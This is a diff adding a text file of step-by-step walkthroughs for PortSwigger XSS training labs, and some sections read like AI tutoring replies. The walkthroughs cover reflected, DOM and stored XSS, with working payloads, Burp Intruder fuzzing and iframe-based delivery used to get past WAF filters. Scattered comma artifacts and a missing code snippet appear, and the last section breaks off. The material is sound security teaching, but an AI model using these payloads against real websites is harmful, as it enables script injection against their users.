@@ -1,0 +1,706 @@
+Reflected XSS into HTML context with nothing encoded
+Step-by-step Solution: 
+This lab involves a search function where user input is reflected directly onto the page without any encoding. The goal is to perform a Cross-Site Scripting (XSS) attack that calls the alert() function.
+Step 1: Open the lab and enter a simple string (like test) into the search box. In Burp Suite, go to the Proxy tab and ensure Intercept is on. Click Search to capture the GET request. It will look like this: GET /?search=test HTTP/1.1.
+Step 2: Right-click the captured request and select Send to Repeater (or press Ctrl+R). This allows you to modify and test the input multiple times.
+Step 3: In the Repeater tab, locate the search parameter. Modify the value to include a basic JavaScript payload that triggers an alert box. Payload: <script>alert(1)</script> Because the application performs no encoding, it will not change the < and > characters into HTML entities (like &lt; and &gt;). This means the browser will interpret your input as a literal <script> element rather than plain text.
+Step 4: Click Send in Burp Repeater to confirm the payload is reflected in the response. To solve the lab, right-click the response, select Show response in browser, and copy the URL into your browser. When the page loads, the JavaScript will execute, an alert box will appear, and the lab will be marked as solved.
+Why this worked
+The browser received the HTML from the server and saw the <script> tag. Since the server didn't change the < to &lt; (encoding), the browser assumed it was a legitimate instruction to run JavaScript.
+Does this step-by-step process make sense to you, or would you like me to explain more about how the Burp Suite Proxy works? If you're feeling confident, we can move on to a lab where the application does try to block certain characters!
+
+DOM XSS in document.write sink using source location.search
+Step-by-step Solution:
+This lab features a DOM-based vulnerability where the application uses the document.write JavaScript function (the sink) to write data to the page. This data is taken directly from the URL's query string (the source) without any validation.
+Step 1: Identify the Vulnerable Code
+•	Open the lab and enter a test string like beginner in the search box.
+•	Right-click on the page and select Inspect (or press F12) to open the browser’s developer tools.
+•	In the Elements tab, look for a <script> block. You will see code that looks like this: document.write('<img src="/resources/images/tracker.gif?searchTerms='+query+'">');
+•	This shows that your search term (query) is being placed directly inside the src attribute of an <img> tag.
+Step 2: Capture the Request in Burp Suite
+•	Go to the Proxy tab in Burp Suite and ensure Intercept is on.
+•	Perform the search for beginner again. Burp will capture the request: GET /?search=beginner HTTP/1.1.
+•	Right-click and select Send to Repeater. While DOM XSS happens in the browser, using Repeater helps you visualize how the search parameter is handled in the initial HTML response.
+Step 3: Craft the Payload to "Break Out"
+•	To execute JavaScript, you must first close the src attribute and the <img> tag that the developers started.
+•	In the Repeater tab, change the search value to: "><script>alert(1)</script>
+•	Breakdown:
+o	": Closes the src attribute.
+o	>: Closes the <img> tag.
+o	<script>alert(1)</script>: Starts a new script to trigger the alert.
+Step 4: Execute and Solve
+•	Right-click the modified request in Repeater and select Show response in browser.
+•	Copy the URL and paste it into your browser.
+•	When the page loads, the browser executes the document.write function, which now includes your injected script. An alert box will pop up, and the lab will be solved.
+Key Concept for Beginners
+•	In Reflected XSS, the server sends the malicious script back to you. In DOM XSS, the server sends a legitimate script (the one using document.write), and that script accidentally executes your malicious input once it reaches your browser.
+•	Does that help clarify the difference between Reflected and DOM-based attacks? If you're ready, we can look at a lab where the document.write sink is inside a different HTML element!
+
+DOM XSS in innerHTML sink using source location.search
+Step-by-step Solution:
+This lab demonstrates a DOM XSS vulnerability where the application uses the innerHTML sink to render data from the URL. Unlike document.write, the innerHTML sink does not execute <script> elements, so a different approach is required.
+Step 1: Identify the Vulnerable Sink
+•	Open the lab and search for a random string (e.g., test).
+•	Open your browser’s developer tools (F12) and inspect the "search results" text.
+•	Find the script responsible for displaying the search term. You will see code that looks like this: document.getElementById('searchMessage').innerHTML = query;
+•	The innerHTML property tells the browser to render the string as HTML, but modern browsers block <script> tags injected through innerHTML as a security measure.
+Step 2: Capture and Analyze the Request
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Perform the search for test again.
+•	Right-click the captured request and select Send to Repeater.
+•	Observe that the search parameter in the URL is the "source" that feeds into the innerHTML "sink".
+Step 3: Craft an Event-Handler Payload
+•	Since you cannot use <script> tags, you must use an HTML element that triggers an event, such as an <img> tag with an onerror attribute.
+•	Payload: <img src=1 onerror=alert(1)>
+•	Breakdown: This payload attempts to load an image from an invalid source (1). When the load fails, the onerror event handler executes your JavaScript code.
+Step 4: Execute the Attack
+•	In the Repeater tab, replace the search term with the payload: ?search=<img src=1 onerror=alert(1)>.
+•	Click Send.
+•	Right-click the response and select Show response in browser. Copy and paste the URL into your browser.
+•	The page will load, the broken image will trigger the onerror event, and the alert(1) box will appear, solving the lab.
+Why this is different from the previous lab
+•	In the document.write lab, the browser executes <script> tags immediately as they are written to the document. In this lab, innerHTML allows you to inject HTML, but it specifically prevents <script> tags from running, forcing you to use event handlers like onerror or onload to achieve execution.
+
+DOM XSS in jQuery anchor href attribute sink using location.search
+Step-by-step Solution:
+This lab contains a DOM-based cross-site scripting vulnerability in the "Submit feedback" page. It uses the jQuery library’s attr() function (the sink) to change the href attribute of an anchor element using data from the location.search source.
+Step 1: Locate the Vulnerable Script
+•	Go to the Submit feedback page of the lab.
+•	Open the browser developer tools (F12) and inspect the page source.
+•	Look for a script at the bottom that uses jQuery. You will see code similar to this:
+•	This code takes whatever is in the returnPath URL parameter and places it directly into the href attribute of the "Back" link.
+Step 2: Capture the Request in Burp Suite
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Refresh the "Submit feedback" page in your browser.
+•	Burp will capture a request like: GET /feedback?returnPath=/ HTTP/1.1.
+Step 3: Modify the Parameter in Repeater
+•	Right-click the request and select Send to Repeater (Ctrl+R).
+•	In the Repeater tab, find the returnPath parameter.
+•	Change the value from / to the following JavaScript payload: Payload: javascript:alert(1).
+•	The modified line should look like: GET /feedback?returnPath=javascript:alert(1) HTTP/1.1.
+Step 4: Execute and Solve
+•	Click Send in Repeater.
+•	Right-click the response and select Show response in browser. Copy the URL.
+•	Paste the URL into your browser. You will see the feedback page.
+•	Click the "Back" link at the bottom of the page.
+•	Since the href is now set to javascript:alert(1), clicking it executes the code, triggers the alert box, and solves the lab.
+Why this worked
+•	The attr() function in jQuery is a dangerous sink when used with attributes like href. By using the javascript: pseudo-protocol, we can tell the browser to execute code instead of navigating to a new web address.
+
+DOM XSS in jQuery selector sink using a hashchange event
+Step-by-step Solution:
+This lab demonstrates a DOM-based vulnerability where an application uses the jQuery $() selector function as a sink. The attack is triggered by a hashchange event, which takes the URL hash (the source) and passes it to the sink.
+Step 1: Identify the Vulnerable Script
+•	Open the lab and view the page source (Ctrl+U).
+•	Find the script at the bottom of the page that listens for the hashchange event: $(window).on('hashchange', function() { var post = $(location.hash); ... });.
+•	The location.hash property contains everything in the URL starting from the # symbol. This script takes that hash and passes it directly into the jQuery selector function, which is a dangerous practice.
+Step 2: Craft the XSS Payload
+•	In many versions of jQuery, the $() function will create new HTML elements if the string passed to it starts with a < character.
+•	To solve the lab, you must provide a payload that triggers the print() function.
+•	Payload: <img src=x onerror=print()>.
+•	When this is processed by jQuery, it will create an image element. Since the image source x does not exist, the onerror event handler will execute the print() function.
+Step 3: Deliver the Exploit via the Exploit Server
+•	Because the script only runs when the hash changes, you cannot simply paste the payload into the URL yourself to solve the lab for the "victim"; you must trigger the event for them.
+•	Go to the Exploit Server and add the following to the Body section: <iframe src="https://YOUR-LAB-ID.web-security-academy.net/#" onload="this.src += '<img src=x onerror=print()>'"></iframe>.
+•	Breakdown:
+1.	The iframe initially loads the home page with a trailing #.
+2.	Once the iframe finishes loading, the onload event appends the payload to the URL.
+3.	This changes the hash, triggering the hashchange event inside the victim's browser.
+Step 4: Execute and Solve
+•	Click Store and then Deliver exploit to victim.
+•	The victim's browser will load the iframe, the hash will change, the jQuery selector will execute your payload, and the print() function will be called, solving the lab.
+Why this is unique
+•	Unlike previous labs that used location.search (query parameters), the source here is location.hash. The hash is a purely client-side value that is never sent to the server, meaning the vulnerability exists entirely within the browser's execution of JavaScript.
+
+Reflected XSS into attribute with angle brackets HTML-encoded
+Step-by-step Solution:
+This lab demonstrates an XSS vulnerability where your input is reflected inside an HTML attribute. Because the server encodes < and >, you cannot use a <script> tag. Instead, you must "break out" of the attribute and inject an event handler.
+Step 1: Identify the Reflection Point
+•	Open the lab and search for a test string like beginner.
+•	Right-click the search result in your browser and select Inspect. You will see your input reflected inside an input tag's value attribute: <input ... value="beginner">
+Step 2: Capture the Request in Burp Suite
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Perform the search for beginner again.
+•	Right-click the captured request and select Send to Repeater (Ctrl+R).
+Step 3: Craft the Attribute-Based Payload
+•	Since you cannot use < to start a new tag, you must use a double quote (") to close the value attribute and then add a new attribute to the existing tag.
+•	Payload: " onmouseover="alert(1)
+•	Breakdown:
+o	": This closes the value attribute.
+o	onmouseover: This is an event handler that runs JavaScript when a user moves their mouse over the element.
+o	="alert(1): This assigns the JavaScript command to the event handler.
+Step 4: Execute and Solve
+•	In the Repeater tab, replace the search term with the payload and click Send.
+•	Confirm in the response that the tag now looks like: <input ... value="" onmouseover="alert(1)">
+•	Right-click the response, select Show response in browser, and paste the URL into your browser.
+•	To trigger the alert, simply move your mouse over the search box. The alert box will appear, and the lab will be solved.
+Why this worked
+•	The application correctly blocked you from creating new HTML tags by encoding < and >, but it failed to prevent you from adding new attributes to the existing tag. By using a double quote, you were able to "escape" the data field and inject executable code directly into the HTML element.
+
+Stored XSS into anchor href attribute with double quotes HTML-encoded
+Step-by-step Solution:
+This lab features a Stored XSS vulnerability in the comment functionality. The application takes the "Website" input from a user and places it inside the href attribute of an anchor (<a>) tag. While the application encodes angle brackets and double quotes, it fails to block the javascript: pseudo-protocol,,.
+Step 1: Identify the Reflection Point
+•	Go to any blog post and submit a comment.
+•	In the "Website" field, enter a placeholder like http://test.com.
+•	After posting, inspect the comment author's name in your browser. You will see your input inside a link: <a href="http://test.com">Name</a>,.
+Step 2: Capture the Submission in Burp Suite
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Submit another comment, but this time, prepare to modify the request in Burp.
+•	Once captured, right-click the POST /post/comment request and select Send to Repeater,.
+Step 3: Inject the JavaScript Payload
+•	In the Repeater tab, find the website parameter.
+•	Because the server encodes " and < >, you cannot break out of the attribute or start a new tag. However, the href attribute allows the javascript: protocol.
+•	Payload: javascript:alert(1)
+•	Modify the website value so it looks like this: website=javascript:alert(1),.
+Step 4: Execute and Solve
+•	Click Send in Repeater and then disable Intercept in the Proxy tab to let the request finish.
+•	Go back to the blog post where you left the comment.
+•	Click on the Author's Name (the link you just created).
+•	Since the href is set to javascript:alert(1), the browser will execute the code, an alert box will appear, and the lab will be solved,.
+Why this worked
+•	Even though the application was "secure" against traditional tag injection (by encoding < and >), it was still vulnerable because it allowed a dangerous URI scheme. In an href attribute, javascript: tells the browser to treat the following string as code to be executed when the link is clicked.
+
+Reflected XSS into a JavaScript string with angle brackets HTML encoded
+Step-by-step Solution:
+In this lab, your input is reflected inside a JavaScript string within a <script> tag. Because the application HTML-encodes angle brackets (< and >), you cannot use the </script> tag to break out. Instead, you must break out of the JavaScript string itself.
+Step 1: Identify the Reflection Point
+•	Open the lab and search for a test string like learning.
+•	Right-click the page and select View Page Source (Ctrl+U).
+•	Search for learning. You will see it inside a JavaScript variable, looking something like this: var searchTerms = 'learning';,,.
+Step 2: Capture the Request in Burp Suite
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Perform the search for learning again in your browser.
+•	Right-click the captured request and select Send to Repeater,,.
+Step 3: Craft the "Breakout" Payload
+•	To execute your own code, you need to close the string and the current JavaScript statement, then add your command.
+•	Payload: ';alert(1)//
+•	Breakdown:
+o	': This single quote closes the string that the developer started.
+o	;: This semicolon ends the current line of JavaScript code.
+o	alert(1): This is your malicious command.
+o	//: This is a JavaScript comment. It tells the browser to ignore everything that follows on that line (like the original closing ' and ;), preventing a syntax error,,.
+Step 4: Execute and Solve
+•	In the Repeater tab, replace the search term with the payload: ?search=';alert(1)//.
+•	Click Send.
+•	Confirm in the response that it now looks like: var searchTerms = '';alert(1)//';.
+•	Right-click the response, select Show response in browser, and paste the URL into your browser.
+•	The alert box will appear immediately as the page loads, and the lab will be solved,,.
+Why this worked
+•	Since you couldn't use HTML tags (because of the encoding), you pivoted to a JavaScript-level injection. By manipulating the syntax of the script itself, you forced the browser to execute your code as a legitimate part of the page's logic.
+
+DOM XSS inside a select element
+Step-by-step Solution:
+This lab contains a DOM XSS vulnerability where the application uses a select element as part of a stock-check feature. It uses the document.write sink to populate the dropdown based on the storeId parameter from the URL (the source).
+Step 1: Identify the Vulnerable Sink
+•	Open any product page in the lab.
+•	Scroll down to the "Check stock" section.
+•	Open the browser's developer tools (F12) and inspect the <select> element.
+•	Notice a script that reads the storeId parameter from the URL and writes it into the page using document.write. The code will look something like this: var stores = ["London","Paris","Milan"]; ... var store = (new URLSearchParams(window.location.search)).get('storeId'); ... document.write('<option selected>' + store + '</option>');.
+Step 2: Capture the Request
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Select a store and click Check stock.
+•	Burp will capture the request, which includes the storeId parameter in the URL: GET /product?productId=1&storeId=London HTTP/1.1.
+Step 3: Craft the Payload
+•	Since your input is being placed inside an <option> tag, you must first close that tag and then inject your script.
+•	Payload: </option><script>alert(1)</script>
+•	Breakdown:
+o	</option>: This closes the option tag that the developer started.
+o	<script>alert(1)</script>: This starts a new script block to execute the alert.
+Step 4: Execute and Solve
+•	In the Repeater tab (Ctrl+R), modify the storeId parameter in the URL to include your payload: ?productId=1&storeId=</option><script>alert(1)</script>.
+•	Click Send.
+•	Right-click the response, select Show response in browser, and paste the URL into your browser.
+•	The page will load, the browser will interpret your injected </option> and <script> tags, and the alert box will appear, solving the lab.
+Why this worked
+•	The document.write function simply takes the string provided and writes it directly into the HTML document. Because the application did not sanitize or encode the storeId parameter, you were able to inject your own HTML tags, which the browser then executed as part of the page's structure.
+
+DOM XSS in AngularJS expression
+Step-by-step Solution:
+This lab contains a DOM-based XSS vulnerability within an AngularJS expression. AngularJS is a JavaScript framework that evaluates anything inside double curly braces {{ }}. If your input is reflected inside an HTML element managed by AngularJS (marked by the ng-app attribute), you can execute code without using <script> tags.
+Step 1: Identify the AngularJS Framework
+•	Open the lab and enter a random string like test in the search box.
+•	Right-click the page and select Inspect (F12).
+•	Look at the <body> or a top-level <div> tag. You will see the attribute ng-app. This confirms that the page is using AngularJS to process the content.
+Step 2: Capture and Test the Sink in Burp Suite
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Perform a search for a simple mathematical expression to see if the framework evaluates it.
+•	Test Payload: {{7*7}}
+•	In the Repeater tab, send the request. If the browser displays 49 instead of the literal text {{7*7}}, you have confirmed that the "sink" is an AngularJS expression.
+Step 3: Craft the XSS Payload
+•	AngularJS prevents you from calling global functions like alert() directly inside braces. You must use the constructor of a built-in AngularJS object to execute your code.
+•	Payload: {{$on.constructor('alert(1)')()}}
+•	Breakdown:
+o	$on: A built-in AngularJS object.
+o	.constructor('alert(1)'): Accesses the function constructor to create a new function containing your malicious code.
+o	(): Immediately executes that newly created function.
+Step 4: Execute and Solve
+•	In the Repeater tab, replace your search term with the payload: ?search={{$on.constructor('alert(1)')()}}.
+•	Click Send.
+•	Right-click the response, select Show response in browser, and paste the URL into your browser.
+•	The page will load, AngularJS will evaluate the expression, the alert box will appear, and the lab will be solved.
+Why this worked
+•	The application "thinks" it is safe because it might be encoding angle brackets (< >), but AngularJS treats the double curly braces as a command to execute logic. By leveraging the framework's own internal objects, you bypassed traditional XSS filters.
+
+Reflected DOM XSS
+Step-by-step Solution:
+In this lab, the application is vulnerable to Reflected DOM XSS. This occurs when the server reflects data from an HTTP request into a response that is then processed by a dangerous JavaScript "sink" in the browser,.
+Step 1: Identify the Reflection and the Sink
+•	Open the lab and enter a test string like test into the search box.
+•	In Burp Suite, go to the Proxy tab and notice that the search results are returned as a JSON object, not as HTML.
+•	Open the browser developer tools (F12) and find the script handling the search. You will see it uses the eval() function (a dangerous sink) to process the JSON response: eval('(' + xhr.responseText + ')'),.
+Step 2: Capture the Request in Burp Suite
+•	Ensure Intercept is on in the Proxy tab.
+•	Search for test again to capture the request: GET /search-results?search=test.
+•	Right-click and select Send to Repeater (Ctrl+R),.
+Step 3: Craft the Breakout Payload
+•	Because your input is reflected inside a JSON string that is then passed to eval(), you must break out of the JSON structure to execute your own code.
+•	Payload: \"-alert(1)}//
+•	Breakdown:
+o	\": This escapes the double quote to "close" the JSON string value.
+o	-alert(1): This executes your JavaScript. The hyphen - is used to keep the syntax valid for the eval() function.
+o	}: This closes the JSON object.
+o	//: This is a comment that tells the browser to ignore the rest of the original JSON data, preventing syntax errors,.
+Step 4: Execute and Solve
+•	In the Repeater tab, replace the search term with the payload: ?search=\"-alert(1)}//.
+•	Click Send.
+•	Right-click the response, select Show response in browser, and paste the URL into your browser.
+•	The eval() function will process your payload, the alert box will appear, and the lab will be solved,.
+Why this is unique
+•	This attack is a hybrid. The Reflected part is the server putting your input into the JSON response. The DOM part is the client-side JavaScript (eval()) taking that reflected data and executing it.
+
+Stored DOM XSS
+Step-by-step Solution:
+This lab features a Stored DOM XSS vulnerability in the blog's comment functionality. The application stores your comment on the server and then uses a JavaScript "sink" to dynamically render it on the page for every user who visits the blog post,.
+Step 1: Identify the Vulnerable Script and Sink
+•	Go to any blog post and submit a comment with a unique string like findme.
+•	Open the browser's developer tools (F12) and look for a script that handles comments (often found at the bottom of the page source).
+•	You will see a function that fetches comments via an AJAX request and processes the JSON data.
+•	Look for where the script uses the innerHTML sink to add the comment content to the page, such as: element.innerHTML = comment.content;,.
+Step 2: Craft the Payload
+•	Because the innerHTML sink is used, a standard <script> tag will not execute. You must use an HTML element that triggers a JavaScript event.
+•	Payload: <img src=1 onerror=alert(1)>
+•	Breakdown:
+o	<img src=1>: Attempts to load an image from an invalid source.
+o	onerror=alert(1): Executes the alert() function when the image inevitably fails to load,.
+Step 3: Submit the Malicious Comment
+•	Submit a new comment on the blog post.
+•	Paste your payload into the Comment field.
+•	Fill in the rest of the required fields and click Post Comment,.
+Step 4: Execute and Solve
+•	Refresh the blog post page or navigate back to it.
+•	The browser will fetch the stored comments, the JavaScript will process your payload, and the innerHTML sink will render the broken image tag.
+•	The onerror event will fire immediately, the alert box will appear, and the lab will be solved,.
+Why this is different from Reflected DOM XSS
+In the Reflected version, the payload is only triggered if someone clicks a malicious link you've crafted. In this Stored version, the payload is permanently saved in the application's database. This means every single user who views the blog post will be targeted automatically,.
+
+Reflected XSS with most tags blocked
+Step-by-step Solution:
+This lab features a Web Application Firewall (WAF) that blocks most common HTML tags. To solve it, you must use Burp Intruder to "fuzz" the application to find which tags and event handlers are allowed.
+Step 1: Identify Allowed Tags
+•	Open the lab and search for a random string. Capture the request in Burp Proxy and send it to Intruder (Ctrl+I).
+•	In the Positions tab, find the search parameter and replace your search term with a pair of angle brackets: <§§>.
+•	Go to the Payloads tab. Under Payload settings, paste a list of all standard HTML tags (you can find this list on PortSwigger’s XSS Cheat Sheet).
+•	Start the attack. Sort the results by Status. Most tags will return a 403 Forbidden, but one (likely the <body> tag) will return a 200 OK.
+Step 2: Identify Allowed Attributes
+•	Go back to the Positions tab in Intruder. Change the payload position to test for event handlers within the allowed tag: <body §payload§=1>.
+•	In the Payloads tab, clear the previous list and paste a list of event handlers (e.g., onresize, onerror, onfocus).
+•	Start the attack and look for a 200 OK. You will find that onresize is allowed.
+Step 3: Craft the Exploit Payload
+•	Now that you know <body> and onresize are allowed, you can trigger the print() function. However, you need the victim's browser to trigger the "resize" event automatically.
+•	Payload: <body onresize="print()">
+Step 4: Deliver via the Exploit Server
+•	Go to the Exploit Server and enter the following into the Body section: <iframe src="https://YOUR-LAB-ID.web-security-academy.net/?search=<body onresize=print()>" onload=this.style.width='100px'></iframe>
+•	Breakdown:
+1.	The iframe loads the home page with your injected <body> tag.
+2.	Once the iframe loads, its own onload event triggers, changing the iframe's width to 100px.
+3.	This width change triggers the onresize event inside the iframe, which calls print().
+•	Click Store and Deliver exploit to victim to solve the lab.
+Why this worked
+The WAF was configured to block "dangerous" tags like <script>, but it missed the <body> tag. By combining an allowed tag with a specific event handler and using an iframe to force that event to happen, you bypassed the security filter entirely.
+
+Reflected XSS, all tags blocked except custom ones
+Step-by-step Solution:
+In this lab, the Web Application Firewall (WAF) is configured to block every standard HTML tag. However, it fails to block custom tags, which allows you to bypass the filter and execute JavaScript by using an event handler that doesn't rely on standard tags,.
+Step 1: Identify that Standard Tags are Blocked
+•	Open the lab and perform a search. Capture the request in Burp Proxy and send it to Intruder.
+•	In the Positions tab, place the payload markers around a test tag: <§§>.
+•	In the Payloads tab, paste a list of standard HTML tags. Start the attack and observe that every single one returns a 403 Forbidden,.
+Step 2: Discover Allowed Custom Tags
+•	In the Repeater tab, try searching for a completely made-up "custom" tag, such as <mycustomtag>.
+•	Note that the server returns a 200 OK. This proves the WAF only blocks a "blacklist" of known tags and allows anything it doesn't recognize,.
+Step 3: Craft the Custom Tag Payload
+•	Since you are using a custom tag, you need a way to trigger an event automatically. You can use the onfocus event handler combined with the tabindex attribute,.
+•	Payload: <xss id=x onfocus=alert(1) tabindex=1>
+•	Breakdown:
+o	<xss ...>: Creates a custom element named xss.
+o	id=x: Gives the element a unique ID so you can reference it in the URL.
+o	onfocus=alert(1): The JavaScript to run when the element receives focus.
+o	tabindex=1: Makes the custom element "focusable",.
+Step 4: Deliver the Exploit via the Exploit Server
+•	To solve the lab, you must force the victim's browser to focus on your custom tag automatically. You do this by appending #x (the element's ID) to the end of the URL.
+•	Go to the Exploit Server and enter the following into the Body: <script>location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=<xss id=x onfocus=alert(1) tabindex=1>#x';</script>
+•	Breakdown: This script redirects the victim to the search page with your payload. The #x at the end causes the browser to jump to and "focus" on the element with id="x", triggering the onfocus event immediately,.
+•	Click Store and then Deliver exploit to victim to solve the lab.
+Why this worked
+WAFs often rely on a list of "known bad" tags (like <script>, <img>, <body>). By using a tag that doesn't exist in the HTML standard, you flew under the radar of the firewall while still being able to use standard attributes like onfocus that the browser understands,.
+
+Reflected XSS with SVG markup allowed
+Step-by-step Solution:
+This lab uses a Web Application Firewall (WAF) to block common XSS tags and events. However, it fails to block certain elements within the SVG (Scalable Vector Graphics) markup, which allows for a bypass using specific animation events,.
+Step 1: Identify Allowed SVG Tags
+•	Open the lab and search for a random string. Capture this request in Burp Proxy and send it to Intruder (Ctrl+I).
+•	In the Positions tab, place the payload markers around a tag: <§§>.
+•	In the Payloads tab, paste a list of HTML tags from a standard XSS cheat sheet.
+•	Start the attack. You will see that most tags return a 403 Forbidden, but tags like <svg>, <animatetransform>, <title>, and <image> return a 200 OK.
+Step 2: Identify Allowed Events
+•	Go back to the Positions tab in Intruder. Focus on the <animatetransform> tag and test for events: <svg><animatetransform §payload§=1>.
+•	In the Payloads tab, clear the list and paste a list of event handlers.
+•	Run the attack. You will find that the onbegin event handler is allowed by the WAF,.
+Step 3: Craft the SVG Payload
+•	Since <svg>, <animatetransform>, and onbegin are all allowed, you can combine them to execute JavaScript.
+•	Payload: <svg><animatetransform onbegin=alert(1)>
+•	Breakdown:
+o	<svg>: Defines the start of the SVG graphic.
+o	<animatetransform>: An element used to animate a transformation attribute.
+o	onbegin=alert(1): An event that fires when the animation element begins its active duration.
+Step 4: Execute and Solve
+•	In the Repeater tab, replace the search term in the URL with your payload: ?search=<svg><animatetransform onbegin=alert(1)>.
+•	Click Send.
+•	Right-click the response and select Show response in browser. Copy the URL into your browser.
+•	The page will load, the SVG animation will start immediately, the onbegin event will trigger the alert(1) box, and the lab will be marked as solved,.
+Why this worked
+The WAF was configured to block "standard" HTML tags like <script> or <body> and common events like onload or onerror. However, because it permitted the SVG namespace, you were able to use less common tags and animation-specific events that the firewall's rules did not cover,.
+
+Reflected XSS with escaped quotes
+Step-by-step Solution:
+This lab is a progression from the previous one. The application still reflects your input inside a JavaScript string, but it now "escapes" the single quote character (turning ' into \') to prevent you from closing the string and executing code.
+Step 1: Identify the Reflection and the Escape
+•	Open the lab and search for a test string like beginner'.
+•	Right-click and View Page Source (Ctrl+U). Find your reflection inside the script block: var searchTerms = 'beginner\'';.
+•	The application added a backslash (\) before your quote. In JavaScript, \' is an "escaped quote," which the browser treats as a literal character rather than the end of the string.
+Step 2: Use the Backslash to "Escape the Escape"
+•	To bypass this, you need to neutralize the backslash that the application adds. You can do this by providing your own backslash.
+•	In Burp Suite Repeater, modify your search parameter with the following payload.
+•	Payload: \';alert(1)//
+•	Breakdown:
+o	\: This is your own backslash.
+o	': This is the quote you want to use to close the string.
+o	;alert(1)//: This ends the statement, runs your code, and comments out the rest of the line.
+Step 3: Analyze the Resulting Code
+•	When you submit this, the application sees the ' and adds a \.
+•	The final code in the browser becomes: var searchTerms = '\\';alert(1)//';.
+•	Why it works: In JavaScript, \\ represents a single literal backslash. Because the backslash the application added was "consumed" by the one you provided, the single quote (') is now free to act as a delimiter. It closes the string, allowing your alert(1) to execute as a new command.
+Step 4: Execute and Solve
+•	Right-click the response in Repeater, select Show response in browser, and paste the URL into your browser.
+•	The alert box will appear, and the lab will be solved.
+Key Concept for Beginners
+Security filters often work by looking for specific "bad" characters and changing them. By understanding the syntax rules (like how backslashes work in JavaScript), you can often turn the filter's own logic against itself to "smuggle" your payload through.
+
+Stored XSS with various blocked tags
+Step-by-step Solution:
+In this lab, the application’s comment section is protected by a Web Application Firewall (WAF) that blocks most common XSS tags and attributes. You must use Burp Intruder to find the specific "holes" in the firewall to successfully store your script.
+Step 1: Capture the Comment Submission
+•	Go to any blog post and enter a comment.
+•	In Burp Suite, go to the Proxy tab and ensure Intercept is on.
+•	Click Post Comment. Burp will capture the POST /post/comment request.
+•	Right-click the request and select Send to Intruder (Ctrl+I).
+Step 2: Fuzz for Allowed Tags
+•	Go to the Intruder > Positions tab.
+•	Find the comment parameter. Highlight its value and replace it with <§§>.
+•	Go to the Payloads tab. Under Payload settings, paste a list of HTML tags (you can get this from PortSwigger's XSS Cheat Sheet).
+•	Click Start attack. Look for tags that return a 200 OK status instead of 403 Forbidden. You will likely find that a harmless tag like <p> is allowed.
+Step 3: Fuzz for Allowed Attributes
+•	Go back to the Positions tab. Modify the payload position to test for event handlers inside the tag you just found: <p §payload§=1>.
+•	In the Payloads tab, clear the old list and paste a list of event handlers (like onmouseover, onfocus, onmouseenter).
+•	Start the attack. Look for the attribute that returns a 200 OK. In this lab, it is often onmouseenter.
+Step 4: Construct and Submit the Payload
+•	Now that you know <p> and onmouseenter are allowed, go back to the lab in your browser.
+•	Submit a new comment with the following payload in the Comment field: Payload: <p onmouseenter="alert(1)">Hover over me!</p>
+•	After posting, go to the blog post and view your comment.
+Step 5: Execute and Solve
+•	Move your mouse over the text "Hover over me!".
+•	The onmouseenter event will trigger, the alert box will appear, and the lab will be marked as solved.
+Why this worked
+WAFs often use "blacklists" of known dangerous tags like <script>. By using Burp Intruder, you systematically tested every possible tag to find which ones the developer forgot to block. Once you found a "safe" tag that was allowed, you repeated the process to find an event handler that could still execute your JavaScript.
+
+Reflected XSS in canonical link tag
+Step-by-step Solution:
+This lab features a vulnerability in the <link rel="canonical"> tag. The application takes the URL of the current page and reflects it into the href attribute of this tag without proper sanitization. Since the canonical link tag is usually located in the <head> and is invisible to the user, you must use a specific keyboard shortcut (an access key) to trigger the exploit.
+Step 1: Identify the Reflection Point
+•	Open the lab and right-click to View Page Source (Ctrl+U).
+•	Search for "canonical". You will see a tag like this: <link rel="canonical" href="https://your-lab-id.web-security-academy.net/">.
+•	Notice that the URL in the href attribute matches the URL in your browser’s address bar exactly.
+Step 2: Test for Attribute Breakout
+•	Append a single quote (') to the end of the URL in your address bar and press Enter.
+•	Check the page source again. You will see that the quote is reflected, appearing as href="https://.../'" (or href='.../'').
+•	This confirms you can "break out" of the href attribute and add your own attributes to the <link> tag.
+Step 3: Inject the Access Key Payload
+•	To execute JavaScript on an element that isn't visible, you can use the accesskey and onclick attributes.
+•	Payload: 'accesskey='x'onclick='alert(1)'
+•	Add this directly to the end of the URL. Your address bar should look something like: https://your-lab-id.web-security-academy.net/?'accesskey='x'onclick='alert(1)'.
+•	When the page loads, the browser interprets your input as: <link rel="canonical" href="..." accesskey="x" onclick="alert(1)">.
+Step 4: Execute and Solve
+•	To trigger the onclick event, you must press the keyboard combination assigned to the access key 'x'.
+•	On Windows, press ALT + SHIFT + X. On macOS, press CTRL + ALT + X.
+•	The alert(1) box will appear immediately, and the lab will be marked as solved.
+Why this worked
+Even though the <link> tag is not visible on the page, the browser still monitors it for keyboard shortcuts defined by the accesskey attribute. By escaping the href attribute, you were able to turn a passive SEO tag into a hidden trap that executes code when the victim presses a specific key combination.
+
+Reflected XSS into a JavaScript string with escaped backslash
+Step-by-step Solution:
+This lab is even more restrictive than the previous one. The application now escapes both single quotes (') and backslashes (\). This means you can no longer use the "backslash trick" to break out of the JavaScript string. However, the application still fails to encode angle brackets (< >), allowing you to break out of the HTML script block entirely,.
+Step 1: Identify the Reflection and the Filter
+•	Open the lab and search for a test string like test'.
+•	View the page source (Ctrl+U) and find your input: var searchTerms = 'test\'';.
+•	Now try searching for a backslash: test\.
+•	The source will show: var searchTerms = 'test\\';.
+•	Since both ' and \ are escaped, you are effectively "locked" inside that JavaScript string.
+Step 2: Use HTML to Break the JavaScript
+•	Because the application does not encode angle brackets, you can use a closing </script> tag.
+•	The browser's HTML parser runs before the JavaScript engine. When the parser sees </script>, it immediately stops processing the script, even if that tag is technically sitting inside a JavaScript string variable,.
+Step 3: Craft the Payload
+•	Payload: </script><img src=1 onerror=alert(1)>
+•	Breakdown:
+o	</script>: This "kills" the original script block that the developer started.
+o	<img src=1 onerror=alert(1)>: This starts a brand-new HTML element. Since the image source 1 doesn't exist, the onerror event will trigger your JavaScript.
+Step 4: Execute and Solve
+•	Paste the payload into the search box: </script><img src=1 onerror=alert(1)>.
+•	Press Enter.
